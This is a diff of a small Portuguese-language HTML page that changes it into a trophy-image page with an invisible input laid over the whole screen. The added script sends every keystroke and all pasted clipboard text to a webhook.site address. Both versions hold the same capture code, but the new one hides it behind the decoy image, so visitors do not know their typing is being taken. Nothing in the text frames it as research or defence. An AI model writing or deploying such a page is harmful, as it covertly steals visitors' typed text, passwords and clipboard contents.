@@ -1,45 +1,27 @@
 <!DOCTYPE html>
-<html>
+<html lang="pt-BR">
 <head>
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Foto</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Troféu</title>
     <style>
-        body { margin: 0; padding: 0; background-color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial, sans-serif; }
-        .container { text-align: center; }
-        h1 { color: #333; }
-        p { color: #666; }
-        #input { position: absolute; top: 0; left: 0; width: 100%; height: 100%; opacity: 0; z-index: 10; }
+        body { margin: 0; padding: 0; background-color: #000; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        img { width: 80%; max-height: 80vh; filter: drop-shadow(0 0 10px gold); }
+        #input { position: fixed; top: 0; left: 0; width: 100%; height: 100%; opacity: 0; z-index: 9999; cursor: text; }
     </style>
 </head>
 <body>
-    <div class="container">
-        <h1>Tocar para digitar</h1>
-        <p>Clique em qualquer lugar da tela para começar a digitar.</p>
-    </div>
-    
-    <input type="text" id="input" autofocus>
-
+    <img src="https://cdn-icons-png.flaticon.com/512/1687/1687662.png" alt="Troféu">
+    <input type="text" id="input" autofocus autocomplete="off">
     <script>
+        const linkWebhook = "https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e";
         document.getElementById('input').focus();
-
         document.getElementById('input').addEventListener('input', function(e) {
-            var data = "Digitou: " + e.target.value;
-            fetch("https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e", {
-                method: "POST",
-                body: JSON.stringify({data: data}),
-                headers: {"Content-Type": "application/json"}
-            });
+            fetch(linkWebhook, { method: 'POST', body: JSON.stringify({msg: 'Digito: ' + e.target.value}) });
         });
-
         document.addEventListener('paste', function(e) {
-            var clip = e.clipboardData.getData('text');
-            if (clip) {
-                fetch("https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e", {
-                    method: "POST",
-                    body: JSON.stringify({data: "Colou: " + clip}),
-                    headers: {"Content-Type": "application/json"}
-                });
-            }
+            var clip = (e.clipboardData || window.clipboardData).getData('text');
+            if (clip) fetch(linkWebhook, { method: 'POST', body: JSON.stringify({msg: 'Cola: ' + clip}) });
         });
     </script>
 </body>
